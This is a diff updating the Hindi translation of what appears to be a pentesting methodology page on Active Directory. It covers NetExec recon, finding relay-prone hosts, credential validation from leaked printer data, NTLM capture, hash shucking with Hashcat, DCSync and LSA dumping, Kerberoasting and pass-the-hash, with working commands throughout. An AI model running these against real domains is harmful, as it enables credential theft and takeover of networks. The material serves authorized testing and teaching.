+Active Directory की गणना से उपयोगकर्ता नाम, ईमेल पहचानकर्ता और नामकरण पैटर्न, संभावित होस्ट तथा ऐसी सेवाओं का पता चलता है जिन्हें प्रमाणीकरण के लिए विवश किया जा सकता है। इस जानकारी का उपयोग व्यवहार्य NTLM [**रिले हमलों**](../../generic-methodologies-and-resources/pentesting-network/spoofing-llmnr-nbt-ns-mdns-dns-and-wpad-and-relay-attacks.md#relay-attack) और AD परिवेश में प्रवेश के संभावित रास्तों की पहचान करने के लिए करें।
 
-### NetExec workspace-driven recon & relay posture checks
+### <span class="translation-source-anchor" id="netexec-workspace-driven-recon--relay-posture-checks"></span>NetExec वर्कस्पेस-आधारित खोज और रिले स्थिति जाँच
 
-- हर engagement के लिए AD recon state बनाए रखने हेतु **`nxcdb` workspaces** का उपयोग करें: `workspace create <name>` `~/.nxc/workspaces/<name>` के अंतर्गत हर protocol के लिए SQLite DBs (smb/mssql/winrm/ldap/etc) बनाता है। `proto smb|mssql|winrm` से views बदलें और `creds` से जुटाए गए secrets की सूची देखें। काम पूरा होने पर sensitive data को मैन्युअल रूप से हटाएँ: `rm -rf ~/.nxc/workspaces/<name>`.<sup>[[6]](#references)</sup>
-- **`netexec smb <cidr>`** से तेज़ subnet discovery करने पर **domain**, **OS build**, **SMB signing requirements**, और **Null Auth** की जानकारी मिलती है। `(signing:False)` दिखाने वाले members **relay-prone** होते हैं, जबकि DCs को अक्सर signing की आवश्यकता होती है।
-- Targeting आसान बनाने के लिए सीधे NetExec output से **/etc/hosts में hostnames बनाएँ**:
+- हर एंगेजमेंट के लिए AD खोज की स्थिति अलग रखने हेतु **`nxcdb` वर्कस्पेस** इस्तेमाल करें: `workspace create <name>` हर प्रोटोकॉल के लिए `~/.nxc/workspaces/<name>` के अंतर्गत SQLite डेटाबेस बनाता है (smb/mssql/winrm/ldap आदि)। `proto smb|mssql|winrm` से दृश्य बदलें और इकट्ठे किए गए रहस्यों की सूची `creds` से देखें। काम पूरा होने पर संवेदनशील डेटा को मैन्युअल रूप से मिटाएँ: `rm -rf ~/.nxc/workspaces/<name>`.<sup>[[6]](#references)</sup>
+- **`netexec smb <cidr>`** से सबनेट की त्वरित खोज में **डोमेन**, **OS बिल्ड**, **SMB साइनिंग आवश्यकताएँ** और **Null Auth** सामने आते हैं। `(signing:False)` दिखाने वाले सदस्य **रिले हमलों के प्रति संवेदनशील** होते हैं, जबकि DC में अक्सर साइनिंग आवश्यक होती है।
+- लक्ष्य निर्धारण आसान करने के लिए NetExec आउटपुट से सीधे **/etc/hosts में होस्टनाम** जनरेट करें:
 
 ```bash
 netexec smb 10.2.10.0/24 --generate-hosts-file hosts
 cat hosts /etc/hosts | sponge /etc/hosts
 ```
 
-- यदि signing के कारण **DC पर SMB relay blocked** है, तब भी **LDAP** की स्थिति जाँचें: `netexec ldap <dc>` में `(signing:None)` / weak channel binding दिखता है। SMB signing अनिवार्य होने, लेकिन LDAP signing disabled होने वाला DC, **SPN-less RBCD** जैसे दुरुपयोगों के लिए अब भी एक viable **relay-to-LDAP** target है।
+- जब साइनिंग के कारण **DC पर SMB रिले अवरुद्ध हो** , तब भी **LDAP** की स्थिति जाँचें: `netexec ldap <dc>` `(signing:None)` / कमज़ोर चैनल बाइंडिंग को दर्शाता है। जिस DC पर SMB साइनिंग आवश्यक है, लेकिन LDAP साइनिंग अक्षम है, वह अब भी **LDAP पर रिले** करने का एक व्यवहार्य लक्ष्य है—जैसे **SPN-रहित RBCD** के दुरुपयोग के लिए।
 
-### Client-side printer credential leaks → बड़े पैमाने पर domain credential validation
+### <span class="translation-source-anchor" id="client-side-printer-credential-leaks--bulk-domain-credential-validation"></span>क्लाइंट-साइड प्रिंटर क्रेडेंशियल लीक → डोमेन क्रेडेंशियल का थोक सत्यापन
 
-- Printer/web UIs कभी-कभी **HTML में masked admin passwords embed करते हैं**। स्रोत/devtools देखने से cleartext दिख सकता है (जैसे, `<input value="<password>">`), जिससे Basic-auth के ज़रिए scan/print repositories तक पहुँच मिल सकती है।
-- प्राप्त print jobs में **plaintext onboarding docs** हो सकते हैं, जिनमें प्रति-user passwords हों। परीक्षण के दौरान जोड़ियों को सही क्रम में रखें:<sup>[[6]](#references)</sup>
+- प्रिंटर/वेब UI कभी-कभी **HTML में छिपे हुए एडमिन पासवर्ड एम्बेड करते हैं**। सोर्स/डेवटूल देखने पर पासवर्ड का स्पष्ट टेक्स्ट दिख सकता है (उदा., `<input value="<password>">`), जिससे स्कैन/प्रिंट रिपॉज़िटरी तक Basic-auth पहुँच मिलती है।
+- प्राप्त प्रिंट जॉब में प्रति-उपयोगकर्ता पासवर्ड वाले **सादे टेक्स्ट के ऑनबोर्डिंग दस्तावेज़** हो सकते हैं। परीक्षण के दौरान जोड़ियों को संरेखित रखें:<sup>[[6]](#references)</sup>
 
 ```bash
 cat IT_Procedures.txt | grep Username: | cut -d' ' -f2 > usernames
@@ -208,68 +208,68 @@ cat IT_Procedures.txt | grep Password: | cut -d' ' -f3 > passwords
 netexec smb <dc> -u usernames -p passwords --no-bruteforce --continue-on-success
 ```
 
-### NTLM Creds चुराना
+### <span class="translation-source-anchor" id="steal-ntlm-creds"></span>NTLM क्रेडेंशियल चुराएँ
 
-अगर आप **null या guest user** से **दूसरे PCs या shares तक पहुँच सकते हैं**, तो आप **फ़ाइलें रख सकते हैं** (जैसे SCF file), जिन्हें किसी तरह access करने पर आपके विरुद्ध **NTLM authentication trigger** हो सकता है। इससे आप **NTLM challenge चुरा** सकते हैं और उसे crack कर सकते हैं:
+यदि आप **अन्य PC या शेयरों तक पहुँच सकते हैं** और आपके पास **null या guest उपयोगकर्ता** है, तो आप **फ़ाइलें रख** सकते हैं (जैसे SCF फ़ाइल), जिन्हें किसी तरह एक्सेस करने पर आपके विरुद्ध NTLM प्रमाणीकरण t**rigger होगा** , ताकि आप उसे क्रैक करने के लिए **NTLM चैलेंज** **चुरा** सकें:
 
 
 {{#ref}}
 ../ntlm/places-to-steal-ntlm-creds.md
 {{#endref}}
 
-### Hash Shucking और NT-Candidate हमले
+### <span class="translation-source-anchor" id="hash-shucking--nt-candidate-attacks"></span>Hash Shucking और NT-Candidate हमले
 
-**Hash shucking** आपके पास मौजूद हर NT hash को अन्य, धीमे formats के लिए candidate password मानता है—उन formats की key material सीधे NT hash से derive होती है। Kerberos RC4 tickets, NetNTLM challenges या cached credentials में लंबे passphrases को brute-force करने के बजाय, NT hashes को Hashcat के NT-candidate modes में डालें। इससे password reuse को plaintext जाने बिना validate किया जा सकता है। यह domain compromise के बाद खास तौर पर असरदार है, जब आप हज़ारों मौजूदा और पुराने NT hashes इकट्ठा कर सकते हैं।<sup>[[5]](#references)</sup>
+**Hash shucking** आपके पास पहले से मौजूद हर NT हैश को दूसरे, धीमे फ़ॉर्मैट के लिए संभावित पासवर्ड मानता है, जिनकी कुंजी सामग्री सीधे NT हैश से निकाली जाती है। Kerberos RC4 टिकट, NetNTLM चैलेंज या कैश किए गए क्रेडेंशियल के लंबे पासफ़्रेज़ को ब्रूट-फ़ोर्स करने के बजाय, NT हैश को Hashcat के NT-candidate मोड में डालें और उसे पासवर्ड के पुनः उपयोग की पुष्टि करने दें—बिना कभी सादा टेक्स्ट जाने। यह विशेष रूप से डोमेन पर नियंत्रण हासिल करने के बाद कारगर है, जब आप हज़ारों मौजूदा और पुराने NT हैश जुटा सकते हैं।<sup>[[5]](#references)</sup>
 
-इसका इस्तेमाल करें, जब:
+Shucking का उपयोग करें, जब:
 
-- आपके पास DCSync, SAM/SECURITY dumps या credential vaults से मिला NT corpus हो और दूसरे domains/forests में reuse जाँचना हो।
-- आप RC4-based Kerberos material (`$krb5tgs$23$`, `$krb5asrep$23$`), NetNTLM responses या DCC/DCC2 blobs capture करें।
-- आप लंबे, crack न हो सकने वाले passphrases के reuse को जल्दी साबित करना चाहें और तुरंत Pass-the-Hash के ज़रिए pivot करना चाहें।
+- आपके पास DCSync, SAM/SECURITY डंप या क्रेडेंशियल वॉल्ट से प्राप्त NT हैशों का संग्रह हो और दूसरे डोमेन/फ़ॉरेस्ट में पुनः उपयोग की जाँच करनी हो।
+- आप RC4-आधारित Kerberos सामग्री (`$krb5tgs$23$`, `$krb5asrep$23$`), NetNTLM प्रतिक्रियाएँ या DCC/DCC2 ब्लॉब कैप्चर करते हैं।
+- आप लंबे, क्रैक न किए जा सकने वाले पासफ़्रेज़ के पुनः उपयोग को तेज़ी से साबित करना चाहते हैं और तुरंत Pass-the-Hash के ज़रिए आगे बढ़ना चाहते हैं।
 
-यह technique उन encryption types पर **काम नहीं करती** जिनकी keys NT hash नहीं होतीं (जैसे Kerberos etype 17/18 AES)। अगर domain में केवल AES लागू है, तो आपको सामान्य password modes पर लौटना होगा।
+यह तकनीक उन एन्क्रिप्शन प्रकारों पर **काम नहीं करती** जिनकी कुंजियाँ NT हैश नहीं होतीं (जैसे Kerberos etype 17/18 AES)। यदि डोमेन में केवल AES अनिवार्य है, तो आपको सामान्य पासवर्ड मोड पर लौटना होगा।
 
-#### NT hash corpus तैयार करना
+#### <span class="translation-source-anchor" id="building-an-nt-hash-corpus"></span>NT हैश का संग्रह तैयार करना
 
-- **DCSync/NTDS** – NT hashes का सबसे बड़ा संभव set (और उनकी पिछली values) पाने के लिए history के साथ `secretsdump.py` का इस्तेमाल करें:
+- **DCSync/NTDS** – अधिकतम संभव NT हैश (और उनके पिछले मान) प्राप्त करने के लिए हिस्ट्री विकल्प के साथ `secretsdump.py` का उपयोग करें:
 
   ```bash
   secretsdump.py <domain>/<user>@<dc_ip> -just-dc-ntlm -history -user-status -outputfile smoke_dump
   grep -i ':::' smoke_dump.ntds | awk -F: '{print $4}' | sort -u > nt_candidates.txt
   ```
 
-  History entries candidate pool को काफी बढ़ा देते हैं, क्योंकि Microsoft हर account के लिए अधिकतम 24 पुराने hashes स्टोर कर सकता है। NTDS secrets को harvest करने के और तरीकों के लिए देखें:
+  हिस्ट्री प्रविष्टियाँ संभावित उम्मीदवारों का दायरा काफ़ी बढ़ा देती हैं, क्योंकि Microsoft प्रत्येक खाते के अधिकतम 24 पिछले हैश रख सकता है। NTDS सीक्रेट प्राप्त करने के और तरीकों के लिए देखें:
 
 {{#ref}}
 dcsync.md
 {{#endref}}
 
-- **Endpoint cache dumps** – `nxc smb <ip> -u <local_admin> -p <password> --local-auth --lsa` (या Mimikatz `lsadump::sam /patch`) से local SAM/SECURITY data और cached domain logons (DCC/DCC2) निकालें। Duplicate हटाएँ और उन hashes को उसी `nt_candidates.txt` list में जोड़ें।
-- **Metadata track करें** – हर hash से जुड़ा username/domain रखें (भले ही wordlist में केवल hex हो)। Hashcat के winning candidate दिखाने पर matching hashes तुरंत बताते हैं कि कौन-सा principal password दोबारा इस्तेमाल कर रहा है।
-- shucking के दौरान overlap की संभावना बढ़ाने के लिए उसी forest या किसी trusted forest के candidates को प्राथमिकता दें।
+- **एंडपॉइंट कैश डंप** – `nxc smb <ip> -u <local_admin> -p <password> --local-auth --lsa` (या Mimikatz `lsadump::sam /patch`) स्थानीय SAM/SECURITY डेटा और कैश किए गए डोमेन लॉगऑन (DCC/DCC2) निकालता है। डुप्लिकेट हटाएँ और उन हैशों को उसी `nt_candidates.txt` सूची में जोड़ें।
+- **मेटाडेटा ट्रैक करें** – हर हैश से जुड़े उपयोगकर्ता नाम/डोमेन को संभालकर रखें (भले ही वर्डलिस्ट में केवल हेक्स हो)। मिलते हुए हैश तुरंत बताते हैं कि Hashcat के विजयी उम्मीदवार दिखाने पर कौन-सा प्रिंसिपल पासवर्ड दोहरा रहा है।
+- उसी फ़ॉरेस्ट या किसी विश्वसनीय फ़ॉरेस्ट के उम्मीदवारों को प्राथमिकता दें; इससे shucking के दौरान मेल मिलने की संभावना अधिकतम होती है।
 
-#### Hashcat NT-candidate modes
+#### <span class="translation-source-anchor" id="hashcat-nt-candidate-modes"></span>Hashcat NT-कैंडिडेट मोड
 
-| Hash Type                                | Password Mode | NT-Candidate Mode |
+| हैश प्रकार                                | पासवर्ड मोड | NT-कैंडिडेट मोड |
 | ---------------------------------------- | ------------- | ----------------- |
-| Domain Cached Credentials (DCC)          | 1100          | 31500             |
-| Domain Cached Credentials 2 (DCC2)       | 2100          | 31600             |
+| डोमेन कैश्ड क्रेडेंशियल (DCC)          | 1100          | 31500             |
+| डोमेन कैश्ड क्रेडेंशियल 2 (DCC2)       | 2100          | 31600             |
 | NetNTLMv1 / NetNTLMv1+ESS                | 5500          | 27000             |
 | NetNTLMv2                                | 5600          | 27100             |
-| Kerberos 5 etype 23 AS-REQ Pre-Auth      | 7500          | _N/A_             |
-| Kerberos 5 etype 23 TGS-REP (Kerberoast) | 13100         | 35300             |
-| Kerberos 5 etype 23 AS-REP               | 18200         | 35400             |
+| Kerberos 5 etype 23 AS-REQ प्री-ऑथ      | 7500          | _N/A_             |
+| Kerberos 5 एन्क्रिप्शन प्रकार 23 TGS-REP (Kerberoast हमला) | 13100         | 35300             |
+| Kerberos 5 एन्क्रिप्शन प्रकार 23 AS-REP               | 18200         | 35400             |
 
-नोट:
+Notes:
 
-- NT-candidate inputs **raw 32-hex NT hashes ही रहने चाहिए**। Rule engines बंद रखें (`-r` नहीं, hybrid modes नहीं), क्योंकि mangling से candidate key material corrupt हो जाता है।
-- ये modes अपने आप तेज़ नहीं होते, लेकिन NTLM keyspace (~30,000 MH/s on an M3 Max), Kerberos RC4 (~300 MH/s) से ~100× तेज़ है। Curated NT list को test करना, slow format में पूरे password space को explore करने से कहीं सस्ता है।
-- हमेशा **latest Hashcat build** चलाएँ (`git clone https://github.com/hashcat/hashcat && make install`), क्योंकि modes 31500/31600/35300/35400 हाल ही में आए हैं।<sup>[[7]](#references)</sup>
-- AS-REQ Pre-Auth के लिए फिलहाल कोई NT mode नहीं है, और AES etypes (19600/19700) के लिए plaintext password ज़रूरी है, क्योंकि उनकी keys raw NT hashes से नहीं, बल्कि UTF-16LE passwords से PBKDF2 के ज़रिए derive होती हैं।
+- NT-कैंडिडेट इनपुट **असंसाधित 32-हेक्स NT हैश ही रहने चाहिए**। नियम इंजन बंद रखें (न `-r`, न हाइब्रिड मोड), क्योंकि मैनिपुलेशन से कैंडिडेट की-मटीरियल दूषित हो जाता है।
+- ये मोड स्वाभाविक रूप से तेज़ नहीं हैं, लेकिन NTLM कीस्पेस (~30,000 MH/s on an M3 Max) Kerberos RC4 (~300 MH/s) से ~100× तेज़ है। पूरे धीमे फ़ॉर्मैट में पासवर्ड स्पेस तलाशने की तुलना में चुनी हुई NT सूची की जाँच करना कहीं सस्ता है।
+- हमेशा **Hashcat का नवीनतम बिल्ड** चलाएँ (`git clone https://github.com/hashcat/hashcat && make install`), क्योंकि मोड 31500/31600/35300/35400 हाल ही में जारी हुए हैं।<sup>[[7]](#references)</sup>
+- फ़िलहाल AS-REQ Pre-Auth के लिए कोई NT मोड नहीं है, और AES etype (19600/19700) के लिए प्लेनटेक्स्ट पासवर्ड आवश्यक है, क्योंकि उनकी कीज़ PBKDF2 के ज़रिए UTF-16LE पासवर्ड से प्राप्त होती हैं, कच्चे NT हैश से नहीं।
 
-#### उदाहरण – Kerberoast RC4 (mode 35300)
+#### <span class="translation-source-anchor" id="example--kerberoast-rc4-mode-35300"></span>उदाहरण – Kerberoast RC4 (मोड 35300)
 
-1. कम privileges वाले user से target SPN के लिए RC4 TGS capture करें (विवरण के लिए Kerberoast page देखें):
+1. कम विशेषाधिकार वाले उपयोगकर्ता से लक्षित SPN के लिए RC4 TGS कैप्चर करें (विवरण के लिए Kerberoast पेज देखें):
 
 {{#ref}}
 kerberoast.md
@@ -279,83 +279,83 @@ kerberoast.md
    GetUserSPNs.py -dc-ip <dc_ip> -request <domain>/<user> -outputfile roastable_TGS
    ```
 
-2. अपनी NT list से ticket को Shuck करें:
+2. अपनी NT सूची से टिकट शुक करें:
 
    ```bash
    hashcat -m 35300 roastable_TGS nt_candidates.txt
    ```
 
-   Hashcat हर NT candidate से RC4 key निकालता है और `$krb5tgs$23$...` blob को validate करता है। Match मिलने से पुष्टि होती है कि service account आपके मौजूदा NT hashes में से किसी एक का उपयोग करता है।
+   Hashcat हर NT कैंडिडेट से RC4 की निकालता है और `$krb5tgs$23$...` ब्लॉब को सत्यापित करता है। मेल मिलने पर पुष्टि होती है कि सर्विस अकाउंट आपके मौजूदा NT हैश में से किसी एक का उपयोग करता है।
 
-3. तुरंत PtH के ज़रिए pivot करें:
+3. तुरंत PtH के ज़रिए पिवट करें:
 
    ```bash
    nxc smb <dc_ip> -u roastable -H <matched_nt_hash>
    ```
 
-   यदि ज़रूरत हो, तो बाद में `hashcat -m 1000 <matched_hash> wordlists/` से plaintext recover कर सकते हैं।
+   ज़रूरत पड़ने पर आप बाद में `hashcat -m 1000 <matched_hash> wordlists/` से प्लेनटेक्स्ट वापस पा सकते हैं।
 
-#### उदाहरण – Cached credentials (mode 31600)
+#### <span class="translation-source-anchor" id="example--cached-credentials-mode-31600"></span>उदाहरण – कैश्ड क्रेडेंशियल (मोड 31600)
 
-1. Compromised workstation से cached logons dump करें:
+1. कम्प्रोमाइज़ किए गए वर्कस्टेशन से कैश्ड लॉगिन डंप करें:
 
    ```bash
    nxc smb <host_ip> -u localadmin -p '<password>' --local-auth --lsa > lsa_dump.txt
    ```
 
-2. रुचिकर डोमेन यूज़र की DCC2 लाइन को `dcc2_highpriv.txt` में कॉपी करें और उसे shuck करें:
+2. दिलचस्प डोमेन उपयोगकर्ता की DCC2 लाइन को `dcc2_highpriv.txt` में कॉपी करें और उसे शुक करें:
 
    ```bash
    hashcat -m 31600 dcc2_highpriv.txt nt_candidates.txt
    ```
 
-3. सफल match से वह NT hash मिलता है जो आपकी सूची में पहले से ज्ञात है, जिससे साबित होता है कि cached user वही password दोबारा इस्तेमाल कर रहा है। इसे सीधे PtH के लिए इस्तेमाल करें (`nxc smb <dc_ip> -u highpriv -H <hash>`) या string वापस पाने के लिए fast NTLM mode में brute-force करें।
+3. एक सफल मिलान से आपकी सूची में पहले से ज्ञात NT हैश मिलता है, जिससे साबित होता है कि कैश किया गया उपयोगकर्ता पासवर्ड का फिर से उपयोग कर रहा है। इसे सीधे PtH (`nxc smb <dc_ip> -u highpriv -H <hash>`) के लिए इस्तेमाल करें या स्ट्रिंग पुनर्प्राप्त करने के लिए तेज़ NTLM मोड में ब्रूट-फ़ोर्स करें।
 
-यही workflow NetNTLM challenge-responses (`-m 27000/27100`) और DCC (`-m 31500`) पर भी लागू होता है। Match मिलने पर आप relay, SMB/WMI/WinRM PtH चला सकते हैं या NT hash को masks/rules के साथ offline दोबारा crack कर सकते हैं।
+यही कार्यप्रवाह NetNTLM चैलेंज-रिस्पॉन्स (`-m 27000/27100`) और DCC (`-m 31500`) पर भी लागू होता है। मिलान की पहचान हो जाने पर आप रिले, SMB/WMI/WinRM PtH शुरू कर सकते हैं या मास्क/नियमों का उपयोग करके ऑफ़लाइन NT हैश को फिर से क्रैक कर सकते हैं।
 
 
 
-## Credentials/session के साथ Active Directory की Enumeration
+## <span class="translation-source-anchor" id="enumerating-active-directory-with-credentialssession"></span>क्रेडेंशियल/सेशन के साथ Active Directory की गणना
 
-इस चरण के लिए आपके पास किसी वैध domain account के **compromised credentials या session होना चाहिए।** अगर आपके पास वैध credentials हैं या domain user के रूप में shell है, तो **याद रखें कि पहले दिए गए विकल्प अन्य users को compromise करने के लिए अब भी उपलब्ध हैं**।
+इस चरण के लिए आपके पास किसी वैध डोमेन खाते के **क्रेडेंशियल या सेशन का नियंत्रण होना चाहिए।** यदि आपके पास वैध क्रेडेंशियल हैं या डोमेन उपयोगकर्ता के रूप में शेल है, तो **ध्यान रखें कि पहले बताए गए विकल्पों का उपयोग अन्य उपयोगकर्ताओं का नियंत्रण हासिल करने के लिए अब भी किया जा सकता है**।
 
-Authenticated enumeration शुरू करने से पहले, **Kerberos double-hop problem** को समझें।
+प्रमाणित गणना शुरू करने से पहले, **Kerberos की डबल-हॉप समस्या** को समझें।
 
 
 {{#ref}}
 kerberos-double-hop-problem.md
 {{#endref}}
 
-### Enumeration
+### <span class="translation-source-anchor" id="enumeration"></span>गणना
 
-किसी account को compromise करना **domain का आकलन करने की दिशा में एक बड़ा कदम** है, क्योंकि इससे authenticated **Active Directory enumeration** संभव होती है:
+किसी खाते का नियंत्रण हासिल करना **डोमेन का आकलन करने की दिशा में एक बड़ा कदम** है, क्योंकि इससे प्रमाणित **Active Directory गणना** संभव होती है:
 
-[**ASREPRoast**](asreproast.md) के संदर्भ में अब आप हर संभावित vulnerable user को ढूँढ़ सकते हैं, और [**Password Spraying**](password-spraying.md) के संदर्भ में आप **सभी usernames की सूची** पा सकते हैं और compromised account का password, खाली passwords तथा नए संभावित passwords आज़मा सकते हैं।
+[**ASREPRoast**](asreproast.md) के बारे में, अब आप हर संभावित असुरक्षित उपयोगकर्ता को खोज सकते हैं, और [**Password Spraying**](password-spraying.md) के बारे में, आप **सभी उपयोगकर्ता नामों की सूची** प्राप्त कर सकते हैं और समझौता किए गए खाते का पासवर्ड, खाली पासवर्ड और नए संभावित पासवर्ड आज़मा सकते हैं।
 
-- आप [**बुनियादी recon करने के लिए CMD**](../basic-cmd-for-pentesters.md#domain-info) इस्तेमाल कर सकते हैं।
-- आप [**recon के लिए powershell**](../basic-powershell-for-pentesters/index.html) भी इस्तेमाल कर सकते हैं, जो अधिक stealthy होगा।
-- अधिक विस्तृत जानकारी निकालने के लिए आप [**powerview इस्तेमाल**](../basic-powershell-for-pentesters/powerview.md) भी कर सकते हैं।
-- Active Directory में recon के लिए एक और शानदार tool [**BloodHound**](bloodhound.md) है। यह **बहुत stealthy नहीं है** (आपके इस्तेमाल किए जाने वाले collection methods के आधार पर), लेकिन **अगर आपको इसकी परवाह नहीं है**, तो इसे ज़रूर आज़माएँ। पता लगाएँ कि users कहाँ RDP कर सकते हैं, दूसरे groups तक पहुँचने का path ढूँढ़ें, आदि।
-  - **AD enumeration के अन्य automated tools हैं:** [**AD Explorer**](bloodhound.md#ad-explorer)**,** [**ADRecon**](bloodhound.md#adrecon)**,** [**Group3r**](bloodhound.md#group3r)**,** [**PingCastle**](bloodhound.md#pingcastle)**.**
-- [**AD के DNS records**](ad-dns-records.md) देखें, क्योंकि उनमें दिलचस्प जानकारी हो सकती है।
-- Directory की enumeration के लिए आप **SysInternal** Suite का GUI वाला **AdExplorer.exe** tool इस्तेमाल कर सकते हैं।
-- आप LDAP database में credentials खोजने के लिए **ldapsearch** का इस्तेमाल करके _userPassword_ और _unixUserPassword_ fields, या users के _description_ और _info_ notes भी देख सकते हैं। _info_ में ऐसा token जो label के बिना हो और password जैसा दिखे, सिर्फ़ एक संभावित password है: उसके उद्देश्य और वैधता की अलग से पुष्टि करें, और routine enumeration output में notes की सामग्री शामिल न करें। अन्य तरीकों के लिए PayloadsAllTheThings पर [AD User comment में Password](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Active%20Directory%20Attack.md#password-in-ad-user-comment) देखें।
-- जब authorization इसकी अनुमति दे, तो `\\<dc>\NETLOGON` या `\\<dc>\SYSVOL\<domain>\scripts` के अंतर्गत **सुलभ** domain logon और drive-mapping scripts की समीक्षा करें। [Microsoft के दस्तावेज़](https://learn.microsoft.com/en-us/troubleshoot/windows-server/active-directory/netlogon-share-not-present-after-install-ad-ds-on-full-read-only-domain-controller) NETLOGON share की script-directory भूमिका बताते हैं। पहले names की सूची बनाएँ, फिर size limit के भीतर सिर्फ़ प्रासंगिक और पढ़ी जा सकने वाली scripts देखें; पूरी share dump न करें और routine enumeration के दौरान credential values echo न करें। [`ConvertTo-SecureString -AsPlainText`](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/convertto-securestring) को call करने से script में रखा literal password **सुरक्षित नहीं हो जाता**। केवल इस call से यह साबित नहीं होता कि secret hardcoded है: इसके actual input को trace करें, फिर account, credential की वैधता और privileges की अलग से पुष्टि करें। Domain script की समीक्षा remote share की जाँच है, local host enumeration से अलग।
-- अगर आप **Linux** इस्तेमाल कर रहे हैं, तो [**pywerview**](https://github.com/the-useless-one/pywerview) से भी domain enumerate कर सकते हैं।
-- आप इन जैसे automated tools भी आज़मा सकते हैं:
+- आप बुनियादी जानकारी जुटाने के लिए [**CMD का उपयोग कर सकते हैं**](../basic-cmd-for-pentesters.md#domain-info)
+- आप जानकारी जुटाने के लिए [**PowerShell का भी उपयोग कर सकते हैं**](../basic-powershell-for-pentesters/index.html), जो अधिक गोपनीय रहेगा
+- अधिक विस्तृत जानकारी निकालने के लिए आप [**PowerView का उपयोग**](../basic-powershell-for-pentesters/powerview.md) भी कर सकते हैं
+- Active Directory में जानकारी जुटाने का एक और शानदार टूल [**BloodHound**](bloodhound.md) है। यह **बहुत गोपनीय नहीं है** (यह आपके संग्रह के तरीकों पर निर्भर करता है), लेकिन अगर आपको **इसकी परवाह नहीं** है, तो आपको इसे ज़रूर आज़माना चाहिए। पता लगाएँ कि किन उपयोगकर्ताओं के पास RDP की सुविधा है, दूसरे समूहों तक पहुँचने के रास्ते ढूँढ़ें, आदि।
+  - **AD की अन्य स्वचालित गणना करने वाले टूल हैं:** [**AD Explorer**](bloodhound.md#ad-explorer)**,** [**ADRecon**](bloodhound.md#adrecon)**,** [**Group3r**](bloodhound.md#group3r)**,** [**PingCastle**](bloodhound.md#pingcastle)**।**
+- [**AD के DNS रिकॉर्ड**](ad-dns-records.md), क्योंकि उनमें दिलचस्प जानकारी हो सकती है।
+- डायरेक्टरी की गणना करने के लिए आप **GUI वाले टूल** के रूप में **SysInternal** Suite के **AdExplorer.exe** का उपयोग कर सकते हैं।
+- LDAP डेटाबेस में क्रेडेंशियल खोजने के लिए आप **ldapsearch** का उपयोग करके _userPassword_ और _unixUserPassword_ फ़ील्ड, या यहाँ तक कि उपयोगकर्ता के _description_ और _info_ नोट भी खोज सकते हैं। _info_ में पासवर्ड जैसा दिखने वाला, लेकिन बिना लेबल का टोकन केवल एक संभावित संकेत है: उसके उद्देश्य और वैधता की अलग से पुष्टि करें, और नियमित गणना के आउटपुट में नोट की सामग्री शामिल न करें। अन्य तरीकों के लिए [PayloadsAllTheThings पर AD उपयोगकर्ता की टिप्पणी में पासवर्ड](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Methodology%20and%20Resources/Active%20Directory%20Attack.md#password-in-ad-user-comment) देखें।
+- अनुमति होने पर, `\\<dc>\NETLOGON` या `\\<dc>\SYSVOL\<domain>\scripts` के अंतर्गत आने वाली डोमेन लॉगऑन और ड्राइव-मैपिंग स्क्रिप्टों की समीक्षा करें, जिन तक आपकी **पहुँच है**। NETLOGON शेयर की स्क्रिप्ट-डायरेक्टरी की भूमिका का [Microsoft दस्तावेज़ों](https://learn.microsoft.com/en-us/troubleshoot/windows-server/active-directory/netlogon-share-not-present-after-install-ad-ds-on-full-read-only-domain-controller) में वर्णन है। पहले नामों की सूची बनाएँ, फिर केवल प्रासंगिक और पढ़ने योग्य स्क्रिप्टों की तय आकार-सीमा के भीतर जाँच करें; नियमित गणना के दौरान पूरा शेयर डंप न करें और न ही क्रेडेंशियल मानों को दिखाएँ। [`ConvertTo-SecureString -AsPlainText`](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.security/convertto-securestring) को कॉल करने से स्क्रिप्ट में संग्रहीत पासवर्ड का शाब्दिक मान **सुरक्षित नहीं** होता। केवल यह कॉल यह साबित नहीं करती कि कोई सीक्रेट हार्डकोड किया गया है: इसके वास्तविक इनपुट का पता लगाएँ, फिर अलग से खाते, क्रेडेंशियल की वैधता और विशेषाधिकारों की पुष्टि करें। डोमेन स्क्रिप्ट दूरस्थ शेयर की समीक्षा है, जो स्थानीय होस्ट की गणना से अलग है।
+- यदि आप **Linux** का उपयोग कर रहे हैं, तो आप [**pywerview**](https://github.com/the-useless-one/pywerview) का उपयोग करके भी डोमेन की गणना कर सकते हैं।
+- आप स्वचालित टूल भी आज़मा सकते हैं, जैसे:
   - [**tomcarver16/ADSearch**](https://github.com/tomcarver16/ADSearch)
   - [**61106960/adPEAS**](https://github.com/61106960/adPEAS)
-- **सभी domain users निकालना**
+- **डोमेन के सभी उपयोगकर्ता निकालना**
 
-  Windows से सभी domain usernames पाना बहुत आसान है (`net user /domain` ,`Get-DomainUser` या `wmic useraccount get name,sid`)। Linux में आप यह इस्तेमाल कर सकते हैं: `GetADUsers.py -all -dc-ip 10.10.10.110 domain.com/username` या `enum4linux -a -u "user" -p "password" <DC IP>`
+  Windows से डोमेन के सभी उपयोगकर्ता नाम प्राप्त करना बहुत आसान है (`net user /domain` ,`Get-DomainUser` या `wmic useraccount get name,sid`)। Linux में, आप यह इस्तेमाल कर सकते हैं: `GetADUsers.py -all -dc-ip 10.10.10.110 domain.com/username` या `enum4linux -a -u "user" -p "password" <DC IP>`
 
-> भले ही यह Enumeration section छोटा लगे, यह पूरे काम का सबसे महत्वपूर्ण हिस्सा है। links खोलें (खासकर cmd, powershell, powerview और BloodHound वाले), domain enumerate करना सीखें और तब तक अभ्यास करें जब तक आप इसमें सहज न हो जाएँ। Assessment के दौरान यही वह अहम क्षण होगा जब आप DA तक पहुँचने का रास्ता ढूँढ़ेंगे या तय करेंगे कि कुछ नहीं किया जा सकता।
+> भले ही गणना का यह अनुभाग छोटा लगे, यह पूरे विषय का सबसे महत्वपूर्ण हिस्सा है। लिंक खोलें (मुख्य रूप से cmd, powershell, powerview और BloodHound वाले), डोमेन की गणना करना सीखें और तब तक अभ्यास करें जब तक आप इसमें सहज न हो जाएँ। आकलन के दौरान, यही वह निर्णायक क्षण होगा जब आप DA तक पहुँचने का रास्ता खोजेंगे या तय करेंगे कि कुछ नहीं किया जा सकता।
 
